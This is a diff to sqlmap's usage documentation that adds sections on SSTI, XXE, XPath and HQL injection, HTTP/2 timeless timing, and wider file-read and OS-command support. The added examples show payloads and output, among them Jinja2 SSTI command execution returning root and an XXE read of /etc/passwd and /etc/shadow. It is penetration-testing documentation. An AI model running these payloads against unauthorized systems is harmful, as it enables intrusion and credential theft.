+[xx:xx:16] [INFO]   attribute: @active='true'
+[xx:xx:19] [INFO] discovered element: 'username'
+[...]
+[xx:xx:41] [INFO] discovered element: 'password'
+[...]
+[xx:xx:47] [INFO] XPath scan complete
+```
+
+#### Server-side template injection (`--ssti`)
+
+sqlmap fingerprints the template engine (via a randomized-arithmetic proof and a boolean oracle) and, once confirmed, automatically checks whether OS command execution is reachable and advises the takeover switches:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/search?q=x" --ssti --batch
+
+[...]
+[xx:xx:19] [INFO] GET parameter 'q' is vulnerable to SSTI (back-end: 'Jinja2')
+---
+Parameter: q (GET)
+    Type: SSTI
+    Title: SSTI Jinja2 injection
+    Payload: q=x{{ 7*7 }}
+---
+[xx:xx:19] [INFO] in-band arithmetic proof confirmed (control-pair)
+[xx:xx:19] [INFO] boolean oracle confirmed
+[xx:xx:19] [INFO] back-end template engine: 'Jinja2'
+[xx:xx:19] [INFO] the back-end 'Jinja2' allows OS command execution via GET parameter 'q'; you are advised to try '--os-shell' (interactive) or '--os-cmd=<command>' (single command)
+[xx:xx:19] [INFO] SSTI scan complete
+```
+
+Command execution then works through the same switches used for SQL takeover, `--os-cmd` (single command) and `--os-shell` (interactive). The command output is recovered through reflection-proof output framing (or a file-based channel on hardened Java engines), on both Unix and Windows back-ends:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/search?q=x" --ssti --os-cmd="id" --batch
+
+[...]
+[xx:xx:24] [INFO] GET parameter 'q' is vulnerable to SSTI (back-end: 'Jinja2')
+[...]
+os-shell (id) [cycler.__globals__]:
+uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
+[xx:xx:25] [INFO] SSTI scan complete
+```
+
+The Content-Type header vector for Apache Struts2 (CVE-2017-5638, S2-045) is probed automatically as part of `--ssti` and, when present, likewise leads to OS command execution.
+
+#### XML External Entity injection (`--xxe`)
+
+`--xxe` targets an XML request body (supply it via `--data` or a request file loaded with `-r`). Once an external-entity read primitive is confirmed, sqlmap auto-harvests a curated set of high-value host files (a targeted read is possible with `--file-read <path>`):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/xxe/" --data="<user><name>luther</name></user>" --xxe --batch
+
+[...]
+[xx:xx:34] [INFO] in-band XXE file-read impact confirmed; harvested 11 file(s)
+---
+Parameter: (custom) BODY
+    Type: XXE injection
+    Title: In-band file read (auto-harvest, e.g. '/etc/passwd')
+    Payload: <!DOCTYPE user [<!ENTITY ... SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>...
+---
+[xx:xx:34] [INFO] read remote file '/etc/passwd' (749 bytes)
+[xx:xx:34] [INFO] read remote file '/etc/shadow' (290 bytes)
+[xx:xx:34] [INFO] read remote file '/proc/self/environ' (837 bytes)
+[xx:xx:34] [INFO] read remote file '/app/router.php' (3332 bytes)
+[...]
+[xx:xx:34] [INFO] XXE scan complete
+```
+
+For a truly blind target (no in-band reflection and no error leakage), an out-of-band channel can be used by pointing sqlmap at a collector with `--oob-server` (and `--oob-token` when it is a self-hosted, authenticated one); this is opt-in, since it involves a third-party/hosted service.
+
+#### HQL/JPQL injection (`--hql`)
+
+`--hql` detects Hibernate ORM (HQL/JPQL) injection. Because HQL compiles down to SQL, a bare boolean break-out is indistinguishable from ordinary SQL injection, so sqlmap confirms HQL only on positive ORM evidence - either a reflected Hibernate parser diagnostic or an ORM-only construct (e.g. Hibernate's `str()` function) that plain SQL rejects - and then blindly enumerates the mapped entities, their attributes and rows. If no ORM evidence is found it says so and advises re-running without `--hql` to test for classic SQL injection instead.
 
 ### Seconds to delay the DBMS response for time-based blind SQL injection
 
 Option: `--time-sec`
 
 It is possible to set the seconds to delay the response when testing for time-based blind SQL injection, by providing the `--time-sec` option followed by an integer. By default it's value is set to **5 seconds**. 
+
+### HTTP/2 timeless timing
+
+Switch: `--timeless`
+
+Classic time-based blind SQL injection reads a *true/false* bit from the absolute wall-clock delay of a single response, which forces an artificial `SLEEP()`-style delay (`--time-sec`) large enough to stand out above network jitter - making it both slow and noisy.
+
+`--timeless` implements the **timeless timing** attack described by Van Goethem *et al.* in [Timeless Timing Attacks: Exploiting Concurrency to Leak Secrets over Remote Connections](https://www.usenix.org/conference/usenixsecurity20/presentation/van-goethem) (USENIX Security 2020). Instead of measuring absolute time, sqlmap coalesces **two** requests into a single TCP packet and multiplexes them over one HTTP/2 connection. Because both requests share the packet and the network path, jitter affects them equally and cancels out; the only thing left that decides which response completes first is the **server-side** processing-time difference between the two. That makes a sub-millisecond difference - such as the natural gap between a *true* and a *false* boolean branch - readable where absolute timing, drowned in jitter, cannot resolve it. Crucially, this often needs **no** injected `SLEEP` at all: the natural execution-time asymmetry between the branches is enough.
+
+The oracle is only valid when the target actually processes the two multiplexed streams **concurrently** (a serializing front-proxy would make response order track arrival order, not work), so sqlmap first calibrates with a known-asymmetric pair; if the target does not qualify (or does not speak HTTP/2), it transparently falls back to classic time-based blind. When a target is seen to speak HTTP/2 during a normal run, sqlmap emits a one-time hint suggesting `--timeless`.
+
+Because it avoids the multi-second `SLEEP` per bit, `--timeless` is substantially **faster and stealthier** than classic time-based blind on a qualifying HTTP/2 target.
 
 ### Number of columns in UNION query SQL injection
 
@@ -1277,7 +1579,7 @@ database management system users password hashes:
 
 Not only sqlmap enumerated the DBMS users and their passwords, but it also recognized the hash format to be PostgreSQL, asked the user whether or not to test the hashes against a dictionary file and identified the clear-text password for the `postgres` user, which is usually a DBA along the other user, `testuser`, password. 
 
-This feature has been implemented for all DBMS where it is possible to enumerate users' password hashes, including Oracle and Microsoft SQL Server pre and post 2005. 
+This feature has been implemented for all DBMS where it is possible to enumerate users' password hashes, including Oracle and Microsoft SQL Server pre and post 2005. The hash recognizer is not limited to native DBMS hashes: it also identifies (and can attempt to crack) a broad set of modern DBMS and application/framework formats, among them MySQL 8 `caching_sha2_password`, PostgreSQL SCRAM-SHA-256, Oracle 11g/12c, `sha256crypt`/`sha512crypt`, bcrypt (including WordPress `$wp$`), Argon2 (with the optional dependency), Django, Werkzeug, ASP.NET, phpass, Joomla, vBulletin and the generic MD5/SHA family (raw and base64/`{SSHA...}` variants). 
 
 You can also provide the option `-U` to specify the specific user who you want to enumerate and eventually crack the password hash(es). If you provide `CU` as username it will consider it as an alias for current user and will retrieve the password hash(es) for this user. 
 
@@ -1360,8 +1662,8 @@ User can retrieve a DBMS schema by using this switch. Schema listing will contai
 Example against a MySQL target:
 
 ```
-$ python sqlmap.py -u "http://192.168.48.130/sqlmap/mysql/get_int.php?id=1" --s\
-chema--batch --exclude-sysdbs
+$ python sqlmap.py -u "http://192.168.48.130/sqlmap/mysql/get_int.php?id=1" \
+--schema --batch --exclude-sysdbs
 
 [...]
 Database: owasp10
@@ -1503,6 +1805,24 @@ Switch `--search` needs to be used in conjunction with one of the following supp
 * `-T` following a list of comma-separated table names to look for across the whole database management system.
 * `-D` following a list of comma-separated database names to look for across the database management system.
 
+### Retrieve stored procedures and functions
+
+Switch: `--procs`
+
+Alongside tables and columns, sqlmap can enumerate the **stored procedures and functions** defined in the database with `--procs`, retrieving their names and, where the back-end DBMS exposes it, their source definition. This complements schema enumeration when the interesting logic (and sometimes credentials or dynamic SQL) lives in routines rather than in table data.
+
+### Retrieve DBMS comments
+
+Switch: `--comments`
+
+When this switch is provided, sqlmap looks for and retrieves database, table and column **comments/remarks** (metadata that some DBMSes let schema authors attach to objects) during enumeration. Such comments occasionally document what a column holds or leak other useful hints.
+
+### Retrieve running SQL statements
+
+Switch: `--statements`
+
+This switch retrieves the SQL statements currently being **run on the DBMS** (where the back-end exposes such a view, e.g. via a process/activity list). It offers a live window into what other sessions are executing on the server.
+
 ### Run custom SQL statement
 
 Option and switch: `--sql-query` and `--sql-shell`
@@ -1635,7 +1955,7 @@ This feature is available only when the database management system is MySQL or P
 
 Option: `--file-read`
 
-It is possible to retrieve the content of files from the underlying file system when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
+It is possible to retrieve the content of files from the underlying file system when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server, Oracle or H2, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
 
 These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
@@ -1670,7 +1990,7 @@ output/192.168.136.129/files/C__example.exe: PE32 executable for MS Windows (GUI
 
 Options: `--file-write` and `--file-dest`
 
-It is possible to upload a local file to the database server's file system when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
+It is possible to upload a local file to the database server's file system when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server, H2 or HSQLDB, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses. The file specified can be either a textual or a binary file. sqlmap will handle it properly. 
 
 These techniques are detailed in the white paper [Advanced SQL injection to operating system full control](http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857).
 
@@ -1707,9 +2027,11 @@ ytes, same size as the local file '/software/nc.exe.packed'
 
 Option and switch: `--os-cmd` and `--os-shell`
 
-It is possible to **run arbitrary commands on the database server's underlying operating system** when the back-end database management system is either MySQL, PostgreSQL or Microsoft SQL Server, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses.
+It is possible to **run arbitrary commands on the database server's underlying operating system** when the back-end database management system is MySQL, PostgreSQL, Microsoft SQL Server or H2, and the session user has the needed privileges to abuse database specific functionalities and architectural weaknesses.
 
-On MySQL and PostgreSQL, sqlmap uploads (via the file upload functionality explained above) a shared library (binary file) containing two user-defined functions, `sys_exec()` and `sys_eval()`, then it creates these two functions on the database and calls one of them to execute the specified command, depending on user's choice to display the standard output or not. On Microsoft SQL Server, sqlmap abuses the `xp_cmdshell` stored procedure: if it is disabled (by default on Microsoft SQL Server >= 2005), sqlmap re-enables it; if it does not exist, sqlmap creates it from scratch.
+On MySQL and PostgreSQL, sqlmap uploads (via the file upload functionality explained above) a shared library (binary file) containing two user-defined functions, `sys_exec()` and `sys_eval()`, then it creates these two functions on the database and calls one of them to execute the specified command, depending on user's choice to display the standard output or not. On Microsoft SQL Server, sqlmap abuses the `xp_cmdshell` stored procedure: if it is disabled (by default on Microsoft SQL Server >= 2005), sqlmap re-enables it; if it does not exist, sqlmap creates it from scratch. On H2, command execution is achieved by defining a Java `CREATE ALIAS` routine.
+
+The same `--os-cmd` and `--os-shell` options also drive command execution against a confirmed **server-side template injection** point (switch `--ssti`, e.g. Jinja2 or Struts2/OGNL), where the command runs through the template engine rather than the database. See the `--ssti` subsection for details.
 
 When the user requests the standard output, sqlmap uses one of the enumeration SQL injection techniques (blind, inband or error-based) to retrieve it. Vice versa, if the standard output is not required, stacked query SQL injection technique is used to execute the command.
 
@@ -2047,7 +2369,7 @@ In some cases user will be warned that some operations failed because of lack of
 
 Option: `--dump-format`
 
-sqlmap supports three different types of formatting when storing dumped table data into the corresponding file inside an output directory: `CSV`, `HTML` and `SQLITE`. Default one is `CSV`, where each table row is stored into a textual file line by line, and where each entry is separated with a comma character `,` (or one provided with option `--csv-del`). In case of `HTML`, output is being stored into a HTML file, where each row is represented with a row inside a formatted table. In case of `SQLITE`, output is being stored into a SQLITE database, where original table content is replicated into the corresponding table having a same name.
+sqlmap supports four different types of formatting when storing dumped table data into the corresponding file inside an output directory: `CSV`, `HTML`, `SQLITE` and `JSONL`. Default one is `CSV`, where each table row is stored into a textual file line by line, and where each entry is separated with a comma character `,` (or one provided with option `--csv-del`). In case of `HTML`, output is being stored into a HTML file, where each row is represented with a row inside a formatted table. In case of `SQLITE`, output is being stored into a SQLITE database, where original table content is replicated into the corresponding table having a same name. In case of `JSONL`, output is being stored into a [JSON Lines](https://jsonlines.org/) file, where each table row is written as one self-contained JSON object per line (convenient for streaming into other tooling).
 
 ### Force character encoding used for data retrieval
 
@@ -2211,6 +2533,12 @@ def postprocess(page, headers=None, code=None):
     return page.upper() if page else page, headers, code
 ```
 
+### Store run results to a JSON file
+
+Option: `--report-json`
+
+In addition to the human-readable console log and the per-target files stored under the output directory, `--report-json` writes a machine-readable **JSON** report of the run results to the given path. This makes it straightforward to feed sqlmap's findings (detected injection points, back-end DBMS, enumerated data, etc.) into other tooling or CI pipelines.
+
 ### Save options in a configuration INI file
 
 Option: `--save`
@@ -2268,6 +2596,8 @@ com/vuln.php?id=1"
 ### Alerting on successful SQL injection detection
 
 Option: `--alert`
+
+This option runs a host operating-system command (or commands) the moment a SQL injection point is found during a run. It is handy for long unattended or bulk (`-m`) scans, e.g. `--alert="notify-send 'sqlmap found an injection'"` to raise a desktop notification, or to trigger any custom hook. The command is executed once, on first detection.
 
 ### Make a beep sound when SQL injection is found
 
@@ -2725,6 +3055,24 @@ current user is DBA:    True
 
 [*] shutting down at xx:xx:52
 ```
+
+### Graphical and textual user interfaces
+
+Switches: `--gui` and `--tui`
+
+For users who prefer not to work purely on the command line, sqlmap ships two front-ends over the same engine. `--gui` opens a graphical user interface built on the standard-library **Tkinter** toolkit, while `--tui` opens a **textual (ncurses-style)** interface in the terminal. Both let you assemble options and launch a run without memorizing switches. (See [[Dependencies]] for the `tkinter` requirement of `--gui`.)
+
+### List available tamper scripts
+
+Switch: `--list-tampers`
+
+This switch prints the full list of tamper scripts bundled under `tamper/`, each with a short description of the transformation it applies. It is a quick way to discover which WAF/IPS-evasion transformations are available before composing a `--tamper` chain.
+
+### Disable console output truncation
+
+Switch: `--no-truncate`
+
+By default, very long values (e.g. large dumped cell contents) are truncated in the console output for readability - the data is still stored in full in the output files. Use `--no-truncate` to print such values in full on screen as well.
 
 ## API
 
